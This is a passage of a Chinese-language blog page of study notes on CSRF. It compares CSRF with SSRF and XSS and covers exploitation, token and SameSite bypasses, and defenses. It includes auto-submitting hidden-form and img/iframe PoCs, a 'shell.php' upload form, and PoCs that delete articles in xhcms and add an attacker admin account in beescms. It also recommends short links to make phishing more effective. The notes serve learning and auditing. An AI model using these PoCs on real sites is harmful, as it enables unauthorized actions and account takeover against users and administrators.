@@ -1,0 +1,961 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>CSRF 跨站请求伪造 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>CSRF 跨站请求伪造</span></div>
+    <h1 class="board-h1">CSRF 跨站请求伪造</h1>
+    <div class="board-meta">Cross-Site Request Forgery &nbsp;·&nbsp; 1 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">先分清 CSRF / SSRF / XSS，再收 7 种利用方式、8 种 Token 绕过、SameSite Cookie 绕过与服务端防御的正确实现。</p>
+    <div class="board-topics">
+        <span class="board-chip">攻击必要条件与本质</span>
+        <span class="board-chip">CSRF vs SSRF vs XSS</span>
+        <span class="board-chip">经典表单 POST / GET</span>
+        <span class="board-chip">JSON / Multipart CSRF</span>
+        <span class="board-chip">OAuth 缺少 state</span>
+        <span class="board-chip">请求方法切换</span>
+        <span class="board-chip">Token 未验证 / 可预测 / 固定</span>
+        <span class="board-chip">Cookie Tossing</span>
+        <span class="board-chip">SameSite=Lax 与 302 链</span>
+        <span class="board-chip">防御与常见缺陷</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">CSRF 完整知识点总结</a> <span class="board-count">定义、区别对比、利用方式、Token 绕过、SameSite、防御、CMS 审计案例</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">CSRF 完整知识点总结</h2>
+            <p class="board-src-note">定义、区别对比、利用方式、Token 绕过、SameSite、防御、CMS 审计案例</p>
+            <div class="content md-body">
+<h1>CSRF 跨站请求伪造 — 完整知识点总结</h1>
+<hr />
+<h2>一、CSRF 核心定义</h2>
+<p><strong>CSRF (Cross-Site Request Forgery，跨站请求伪造)</strong> 是一种利用受害者已认证会话的客户端攻击。攻击者诱导受害者在已登录目标站点的情况下，从攻击者控制的源（origin）发起<strong>状态变更请求</strong>，从而以受害者身份执行非预期的操作。</p>
+<h3>攻击必要条件</h3>
+<ol>
+<li>受害者已认证（持有有效会话 Cookie）</li>
+<li>服务器仅通过 Cookie 识别会话（无二次校验）</li>
+<li>攻击者能够预测/构造合法的请求参数</li>
+<li>Cookie 可跨源发送（<code>SameSite=None</code> 或旧浏览器默认行为）</li>
+</ol>
+<h3>攻击本质理解</h3>
+<pre><code>┌─────────────┐     构造恶意请求       ┌─────────────┐
+│   攻击者     │ ──────────────────────→ │   受害者     │
+│  (evil.com) │                         │ (已登录bank) │
+└─────────────┘                         └──────┬──────┘
+                                               │ 浏览器自动携带Cookie
+                                               │ 发起跨源请求
+                                               ▼
+                                        ┌─────────────┐
+                                        │   目标站点   │
+                                        │  (bank.com) │
+                                        └─────────────┘
+</code></pre>
+<hr />
+<h2>二、CSRF vs SSRF vs XSS — 核心区别对比</h2>
+<h3>2.1 一句话区别</h3>
+<table>
+<thead>
+<tr>
+<th>攻击类型</th>
+<th>一句话描述</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>CSRF</strong></td>
+<td>利用<strong>受害者的浏览器</strong>向目标站点发送伪造请求（攻击目标站点的用户）</td>
+</tr>
+<tr>
+<td><strong>SSRF</strong></td>
+<td>利用<strong>目标服务器</strong>向内部/外部发送伪造请求（攻击目标服务器本身）</td>
+</tr>
+<tr>
+<td><strong>XSS</strong></td>
+<td>在<strong>受害者浏览器</strong>中执行恶意脚本（攻击目标站点的用户浏览器）</td>
+</tr>
+</tbody>
+</table>
+<h3>2.2 详细对比表</h3>
+<table>
+<thead>
+<tr>
+<th>维度</th>
+<th>CSRF</th>
+<th>SSRF</th>
+<th>XSS</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>全称</strong></td>
+<td>Cross-Site Request Forgery</td>
+<td>Server-Side Request Forgery</td>
+<td>Cross-Site Scripting</td>
+</tr>
+<tr>
+<td><strong>攻击方向</strong></td>
+<td>客户端 → 目标服务器</td>
+<td>目标服务器 → 内部/外部</td>
+<td>注入脚本 → 受害者浏览器</td>
+</tr>
+<tr>
+<td><strong>攻击目标</strong></td>
+<td>目标站点的<strong>用户</strong></td>
+<td>目标站点的<strong>服务器</strong></td>
+<td>目标站点的<strong>用户</strong></td>
+</tr>
+<tr>
+<td><strong>执行位置</strong></td>
+<td>受害者浏览器</td>
+<td>目标服务器端</td>
+<td>受害者浏览器</td>
+</tr>
+<tr>
+<td><strong>利用对象</strong></td>
+<td>用户的认证会话（Cookie）</td>
+<td>服务器的网络访问能力</td>
+<td>浏览器端脚本执行</td>
+</tr>
+<tr>
+<td><strong>是否获取数据</strong></td>
+<td>通常<strong>不读取响应</strong></td>
+<td>通常<strong>读取响应</strong>（可获取内网数据）</td>
+<td>可读取页面DOM/Cookie</td>
+</tr>
+<tr>
+<td><strong>同源策略影响</strong></td>
+<td>不阻止写入（表单可跨源提交）</td>
+<td>不存在（服务端无同源限制）</td>
+<td>是核心障碍（需绕过）</td>
+</tr>
+<tr>
+<td><strong>Cookie 依赖</strong></td>
+<td><strong>强依赖</strong>（自动携带 Cookie）</td>
+<td>不涉及</td>
+<td><strong>强依赖</strong>（常为窃取目标）</td>
+</tr>
+<tr>
+<td><strong>典型Payload</strong></td>
+<td>自动提交表单/自动点击</td>
+<td>URL 参数指向内网</td>
+<td><code>&lt;script&gt;</code>/<code>&lt;svg onload=&gt;</code></td>
+</tr>
+<tr>
+<td><strong>CTF 中常见题型</strong></td>
+<td>Web基础题、OAuth劫持</td>
+<td>Web进阶题、云渗透</td>
+<td>Web必考题、最常出现</td>
+</tr>
+</tbody>
+</table>
+<h3>2.3 攻击流程对比图</h3>
+<pre><code>CSRF 攻击流：
+  Attacker-Site ──(伪造请求)──→ Victim-Browser ──(携带Cookie)──→ Target-Server
+  核心：借用受害者的&quot;合法通行证&quot;(Cookie)
+
+SSRF 攻击流：
+  Attacker ──(构造URL)──→ Target-Server ──(服务端发起请求)──→ Internal-Network
+  核心：让服务器充当&quot;代理&quot;访问内部资源
+
+XSS 攻击流：
+  Attacker ──(注入脚本)──→ Target-Server ──(返回含恶意脚本页面)──→ Victim-Browser
+  核心：在受害者浏览器中执行攻击者控制的JavaScript
+</code></pre>
+<h3>2.4 关键区分点</h3>
+<p><strong>CSRF vs XSS 的核心区别</strong>：
+- XSS 需要<strong>注入脚本到目标页面</strong>（需要输入点存在反射/存储漏洞）
+- CSRF 不需要注入，只需要<strong>诱导用户访问攻击者的页面</strong>，利用浏览器自动携带 Cookie 的机制
+- XSS 可以<strong>绕过所有 CSRF 防御</strong>（因为同源脚本可以读取 CSRF Token）
+- CSRF 是"借用受害者身份发起请求"，XSS 是"在受害者浏览器中执行任意代码"</p>
+<p><strong>CSRF vs SSRF 的核心区别</strong>：
+- CSRF 是<strong>客户端攻击</strong>，请求从受害者浏览器发出
+- SSRF 是<strong>服务端攻击</strong>，请求从目标服务器发起
+- CSRF 利用的是 Cookie 自动携带，SSRF 利用的是服务器网络可达性
+- CSRF 看不到响应（盲打），SSRF 通常可以看到响应
+- SSRF 危害更大：可访问内网、云元数据、文件系统等</p>
+<hr />
+<h2>三、CSRF 常见利用方式</h2>
+<h3>3.1 经典表单 POST 提交</h3>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+&lt;form id=&quot;csrf&quot; action=&quot;https://target.com/account/email/change&quot; method=&quot;POST&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;email&quot; value=&quot;attacker@evil.com&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;confirm_email&quot; value=&quot;attacker@evil.com&quot;&gt;
+&lt;/form&gt;
+&lt;script&gt;document.getElementById('csrf').submit();&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h3>3.2 GET 请求 CSRF</h3>
+<h4>利用 <code>&lt;img&gt;</code> 标签</h4>
+<pre><code class="language-html">&lt;img src=&quot;https://target.com/api/v1/admin/delete-user?id=12345&quot; style=&quot;display:none&quot;&gt;
+</code></pre>
+<p><code>style="display:none;"</code> 的作用是隐藏元素，使受害者在页面上看不到任何异常。</p>
+<h4>利用 <code>&lt;a&gt;</code> 超链接标签</h4>
+<pre><code class="language-html">&lt;a href=&quot;https://target.com/transfer?to=attacker&amp;amount=1000&quot;&gt;点击查看精彩内容&lt;/a&gt;
+</code></pre>
+<p>需要诱导受害者点击，但可通过文字伪装提高成功率。</p>
+<h4>利用 <code>&lt;iframe&gt;</code> 标签</h4>
+<pre><code class="language-html">&lt;iframe src=&quot;https://target.com/transfer?to=attacker&amp;amount=1000&quot; style=&quot;display:none;&quot;&gt;
+</code></pre>
+<p><code>&lt;iframe&gt;</code> 可以在不跳转页面的情况下静默发起请求，配合 <code>display:none</code> 完全隐藏：</p>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+  &lt;iframe src=&quot;https://bank.com/transfer?to=hacker&amp;money=1000&quot; style=&quot;display:none&quot;;&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h4>页面跳转方式</h4>
+<pre><code class="language-html">&lt;script&gt;document.location = 'https://target.com/transfer?to=attacker&amp;amount=1000';&lt;/script&gt;
+</code></pre>
+<h3>3.3 JSON CSRF</h3>
+<p>当端点接受 <code>Content-Type: application/json</code> 且 CORS 配置允许：</p>
+<pre><code class="language-javascript">fetch('https://target.com/api/v1/change-email', {
+  method: 'POST',
+  credentials: 'include',
+  headers: {'Content-Type': 'application/json'},
+  body: JSON.stringify({email: 'attacker@evil.com'})
+});
+</code></pre>
+<p><strong>text/plain 伪装技巧（绕过 Content-Type 限制）</strong>：</p>
+<pre><code class="language-html">&lt;form enctype=&quot;text/plain&quot; method=&quot;POST&quot; action=&quot;https://target.com/api&quot;&gt;
+  &lt;input name='{&quot;email&quot;:&quot;attacker@evil.com&quot;,&quot;ignore&quot;:&quot;' value='&quot;}'&gt;
+&lt;/form&gt;
+&lt;!-- 结果Body: {&quot;email&quot;:&quot;attacker@evil.com&quot;,&quot;ignore&quot;:&quot;=&quot;} --&gt;
+</code></pre>
+<h3>3.4 Multipart Form-Data CSRF</h3>
+<pre><code class="language-html">&lt;form method=&quot;POST&quot; action=&quot;https://target.com/api/update&quot; enctype=&quot;multipart/form-data&quot;&gt;
+  &lt;input name=&quot;email&quot; value=&quot;attacker@evil.com&quot;&gt;
+&lt;/form&gt;
+&lt;script&gt;
+var formData = new FormData();
+formData.append(&quot;file&quot;, new Blob([&quot;malicious&quot;], {type: &quot;text/plain&quot;}), &quot;shell.php&quot;);
+fetch(&quot;https://target.com/upload&quot;, {method: &quot;POST&quot;, credentials: &quot;include&quot;, body: formData});
+&lt;/script&gt;
+</code></pre>
+<h3>3.5 OAuth CSRF（缺少 state 参数）</h3>
+<pre><code>攻击流程：
+1. 攻击者发起 OAuth 流程 → 获取 authorization code
+2. 在交换 code 之前停止流程（截获带 code 的回调 URL）
+3. 将构造的 URL 发送给受害者：
+   https://target.com/oauth/callback?code=ATTACKER_CODE
+4. 受害者的浏览器使用攻击者的 code  → 受害者账户关联到攻击者的 OAuth 身份
+5. 攻击者可以用自己的 OAuth 账户登录为受害者
+</code></pre>
+<h3>3.6 请求方法切换（GET ↔ POST 互换）</h3>
+<p>当服务端使用 <code>$_REQUEST</code>（PHP）接收参数时，请求方法可自由切换，从而绕过仅针对单一方法的防御。</p>
+<p><strong>POST → GET</strong>（将 POST 表单转成 GET 链接，降低利用难度）：</p>
+<pre><code># 原始 POST 请求
+POST /bank.com
+body: money=100&amp;user=hacker
+
+# 转换为 GET 链接
+https://bank.com/transfer?money=100&amp;user=hacker
+</code></pre>
+<pre><code class="language-html">&lt;a href=&quot;https://bank.com/transfer?money=100&amp;user=hacker&quot;&gt;点击这里&lt;/a&gt;
+</code></pre>
+<p><strong>GET → POST</strong>（当 GET 端点有 Referer/Token 防护而 POST 没有时）：</p>
+<p>用 Burp Suite 生成 POST 表单 PoC，以 POST 方式提交原本的 GET 参数。</p>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+&lt;script&gt;history.pushState('', '', '/')&lt;/script&gt;
+&lt;form action=&quot;https://target.com/api/transfer/&quot; method=&quot;POST&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;money&quot; value=&quot;100&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;user&quot; value=&quot;hacker&quot; /&gt;
+  &lt;input type=&quot;submit&quot; value=&quot;Submit request&quot; /&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h3>3.7 短链接伪装</h3>
+<p>当恶意 URL 过长或参数明显时，受害者可能产生怀疑。使用短链接生成器可以隐藏真实 payload：</p>
+<pre><code>原始链接：
+https://bank.com/transfer?to=hacker&amp;amount=10000&amp;confirm=yes
+
+缩短后：
+https://short.url/A8PF7
+</code></pre>
+<pre><code class="language-html">&lt;a href=&quot;https://short.url/A8PF7&quot;&gt;虎哥的东北往事，点击了解&lt;/a&gt;
+</code></pre>
+<p>常用在线短链接服务：<code>ddz.ee</code>、<code>duanlianjie.net</code> 等。短链接在 CTF 和实战中都能显著提高钓鱼成功率。</p>
+<hr />
+<h2>四、Token 绕过技术</h2>
+<h3>4.1 无 Token 存在</h3>
+<p>最简单情况——表单完全没有 CSRF Token。直接构造 POST 表单即可利用。</p>
+<h3>4.2 删除 Token 或发送空 Token</h3>
+<p>应用程序有时只检查 "token 参数存在时" 或 "token 不为空时" 才验证有效性。可尝试：</p>
+<pre><code class="language-http"># 方式一：删除 token 参数
+POST /bank.com
+body: user=hacker&amp;money=100
+
+# 方式二：发送空 token
+POST /bank.com
+body: user=hacker&amp;money=100&amp;token=
+</code></pre>
+<p>如果服务端逻辑是 "有 token 才校验，没 token 跳过"，这两种方式直接绕过。</p>
+<h3>4.3 Token 未验证（最常见！）</h3>
+<p>请求中存在 token 但服务端不验证：
+- 删除 <code>_csrf_token</code> 参数 → 请求是否仍然成功？→ 是 → 直接绕过</p>
+<h3>4.4 Token 与会话绑定但未与用户绑定</h3>
+<pre><code>1. 以 UserA 登录 → 获取 UserA 的 CSRF Token
+2. 在另一个浏览器以 UserB 登录 → 获取 UserB 的 CSRF Token
+3. 在 UserA 的会话中使用 UserB 的 Token
+→ 如果只验证 Token 存在而不验证归属 → 绕过
+</code></pre>
+<h3>4.5 Cookie-Only Token + 子域 Cookie Tossing</h3>
+<p>当服务器将 CSRF Token 放在 Cookie 中并期望在 Header/表单中接收：</p>
+<pre><code>Set-Cookie: csrf=ATTACKER_CONTROLLED
+→ 如果可以从子域设置 Cookie → 设置已知值
+→ 提交表单时 Header 中的 token == Cookie 中的 token → 校验通过
+</code></pre>
+<h3>4.6 静态/可预测 Token</h3>
+<ul>
+<li>所有用户/会话使用相同的 token</li>
+<li><code>token = base64(username)</code> 或 <code>md5(session_id)</code> → 可逆</li>
+<li><code>token = timestamp</code> → 可预测</li>
+</ul>
+<h3>4.7 Token 固定（Pre-Session Token）</h3>
+<pre><code>1. 攻击者访问目标站点 → 获得 CSRF Token T1（未登录状态）
+2. 攻击者通过 Cookie Tossing 或 CRLF 注入将 T1 写入受害者浏览器
+3. 受害者登录 → CSRF Token 未更新
+4. 攻击者用已知的 T1 提交 CSRF 请求 → 成功
+</code></pre>
+<h3>4.8 Burp Suite CSRF Token Tracker（自动更新 Token）</h3>
+<p>当目标使用了动态刷新 Token 机制时，手动抓取 Token 很快就会失效（服务端刷新后旧 Token 变 302）。Burp 的 CSRF Token Tracker 插件可自动识别并更新 Token。</p>
+<p><strong>使用步骤：</strong>
+1. 在 Burp Extender → BApp Store 中搜索安装 <strong>CSRF Token Tracker</strong>
+2. 打开插件，添加目标 Host 和对应的 Token 参数名（如 <code>user_token</code>）
+3. 抓包发送到 Repeater，插件会自动替换每次请求中的 Token 值为最新值
+4. 即使服务端 Token 持续刷新，Repeater 中的请求仍能正常执行</p>
+<p>这个插件在 DVWA High 级别和 Pikachu Token 关卡中可以轻松绕过 Anti-CSRF Token 保护。</p>
+<hr />
+<h2>五、SameSite Cookie 绕过</h2>
+<h3>5.1 SameSite 属性说明</h3>
+<table>
+<thead>
+<tr>
+<th>SameSite 值</th>
+<th>行为</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>None</code></td>
+<td>Cookie 在所有跨站请求中发送（需配合 Secure）</td>
+</tr>
+<tr>
+<td><code>Lax</code></td>
+<td>仅在<strong>顶级导航 GET 请求</strong>中发送跨站 Cookie（现代浏览器默认）</td>
+</tr>
+<tr>
+<td><code>Strict</code></td>
+<td>完全不发送跨站 Cookie</td>
+</tr>
+</tbody>
+</table>
+<h3>5.2 SameSite=Lax 绕过方法</h3>
+<p><strong>方法一：利用 GET 请求</strong></p>
+<pre><code class="language-html">&lt;img src=&quot;https://target.com/account/delete?confirm=yes&quot;&gt;
+&lt;script&gt;document.location = 'https://target.com/transfer?to=attacker&amp;amount=1000';&lt;/script&gt;
+</code></pre>
+<p><strong>方法二：方法重写（Method Override）</strong>
+许多框架支持通过 <code>_method</code> 参数重写 HTTP 方法：</p>
+<pre><code>GET /account/delete?_method=DELETE&amp;confirm=yes HTTP/1.1
+GET /transfer?_method=POST&amp;to=attacker&amp;amount=1000 HTTP/1.1
+</code></pre>
+<p>支持框架：Rails、Laravel、Symfony
+支持的 Header：<code>X-HTTP-Method-Override</code>、<code>X-Method-Override</code></p>
+<p><strong>方法三：2 分钟窗口攻击（Lax+POST 例外）</strong>
+Chrome 对最近设置的 Cookie 有 2 分钟的 Lax 例外（为 OAuth 流程设计）：</p>
+<pre><code class="language-javascript">// 触发登录设置新 Cookie → 立即 CSRF
+window.open('https://target.com/login');
+setTimeout(() =&gt; {
+    const form = document.createElement('form');
+    form.method = 'POST';
+    form.action = 'https://target.com/account/change-email';
+    form.innerHTML = '&lt;input name=&quot;email&quot; value=&quot;attacker@evil.com&quot;&gt;';
+    document.body.appendChild(form);
+    form.submit();
+}, 5000);
+</code></pre>
+<p><strong>方法四：子域名 XSS 绕过（Lax/Strict 均适用）</strong></p>
+<pre><code>XSS 在 sub.target.com → 同站源 → SameSite Cookie 全部发送
+以 XSS 为跳板执行 CSRF
+</code></pre>
+<h3>5.3 302 重定向链绕过</h3>
+<pre><code>攻击者页面 → 302重定向到 https://target.com/transfer?to=attacker&amp;amount=1000
+浏览器以顶级导航方式跟随重定向 → Lax Cookie 被发送
+→ 如果目标接受 GET 执行状态变更 → CSRF 成功
+</code></pre>
+<hr />
+<h2>六、CSRF 防御方法</h2>
+<h3>6.1 服务端防御</h3>
+<table>
+<thead>
+<tr>
+<th>防御方法</th>
+<th>描述</th>
+<th>有效性</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>CSRF Token</strong></td>
+<td>每次请求携带随机生成的、与会话绑定的 Token</td>
+<td>高（需正确实现）</td>
+</tr>
+<tr>
+<td><strong>SameSite Cookie</strong></td>
+<td><code>Set-Cookie: ...; SameSite=Strict/Lax</code></td>
+<td>高（现代浏览器）</td>
+</tr>
+<tr>
+<td><strong>Referer/Origin 验证</strong></td>
+<td>检查请求来源是否为同源</td>
+<td>中（可被绕过）</td>
+</tr>
+<tr>
+<td><strong>二次验证</strong></td>
+<td>敏感操作需要密码/验证码确认</td>
+<td>高</td>
+</tr>
+<tr>
+<td><strong>自定义 Header</strong></td>
+<td>API 要求非标准 Header（触发 CORS 预检）</td>
+<td>高（需正确 CORS 配置）</td>
+</tr>
+<tr>
+<td><strong>双重提交 Cookie</strong></td>
+<td>Cookie 和 Header 中发送相同随机值</td>
+<td>中（子域攻击风险）</td>
+</tr>
+</tbody>
+</table>
+<h3>6.2 CSRF Token 的正确实现要点</h3>
+<pre><code>- 每个会话生成独立的随机 Token
+- Token 与用户会话强绑定（不能跨用户复用）
+- 登录后必须重新生成 Token（防止 Token 固定）
+- Token 需足够长且随机（不可预测）
+- 安全比较（避免时序攻击）
+- 不要在 GET 请求中通过 URL 参数传递 Token
+</code></pre>
+<h3>6.3 常见防御缺陷</h3>
+<pre><code>□ Token 存在但服务端不验证
+□ Token 验证了但未绑定会话（不同用户可互换）
+□ Token 登录后不更新（可固定攻击）
+□ Token 可预测（基于时间戳/用户名等）
+□ Referer 检查为空时放行（可被 suppress referer 绕过）
+□ Origin 检查仅前缀匹配（可被子域绕过）
+□ 缺少 X-Frame-Options（可被 ClickJacking 绕过 CSRF）
+□ CORS 配置错误（Access-Control-Allow-Credentials + 通配符）
+</code></pre>
+<hr />
+<h2>七、实战案例：CMS 审计中的 CSRF 挖掘</h2>
+<h3>7.1 挖掘思路</h3>
+<p>审计后台功能时重点关注：是否携带随机 Token、是否验证 Referer、敏感操作（删除、添加管理员、修改配置）的请求方法。</p>
+<h3>7.2 xhcms — 后台删除文章 CSRF</h3>
+<p>登录后台后发现删除文章功能。抓包分析：</p>
+<pre><code>GET /xhcms/admin/article_del.php?id=5 HTTP/1.1
+Cookie: PHPSESSID=xxx
+</code></pre>
+<p>没有任何 Token 或 Referer 校验。直接用 Burp 构造 CSRF PoC：</p>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+&lt;script&gt;history.pushState('', '', '/')&lt;/script&gt;
+&lt;form action=&quot;http://target.com/xhcms/admin/article_del.php&quot; method=&quot;GET&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;id&quot; value=&quot;5&quot; /&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>管理员访问此页面 → 文章被删除。</p>
+<blockquote>
+<p>注意：CSRF 依赖于浏览器中已存在的认证 Cookie，必须在<strong>同一浏览器</strong>的已登录状态下触发。换浏览器或退出登录后，攻击失效（会跳转到登录页）。</p>
+</blockquote>
+<h3>7.3 beescms — 后台添加管理员 CSRF</h3>
+<p>审计 beescms 后台，发现"添加管理员"功能未检测 Token：</p>
+<pre><code class="language-http">POST /beescms/admin/admin_admin.php?nav=list_admin_user HTTP/1.1
+Content-Type: multipart/form-data
+
+admin_name=attacker&amp;admin_password=123456&amp;admin_password2=123456&amp;action=save_admin
+</code></pre>
+<p>生成 CSRF PoC：</p>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+&lt;script&gt;history.pushState('', '', '/')&lt;/script&gt;
+&lt;form action=&quot;http://target.com/beescms/admin/admin_admin.php?nav=list_admin_user&quot; method=&quot;POST&quot; enctype=&quot;multipart/form-data&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;admin_name&quot; value=&quot;attacker&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;admin_password&quot; value=&quot;123456&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;admin_password2&quot; value=&quot;123456&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;action&quot; value=&quot;save_admin&quot; /&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>管理员访问 → 攻击者账户添加为管理员，实现权限维持。</p>
+<h3>7.4 DVWA 各等级实战</h3>
+<h4>Low — 无任何防护</h4>
+<p>修改密码功能，GET 传参，无 Token 无 Referer 校验。</p>
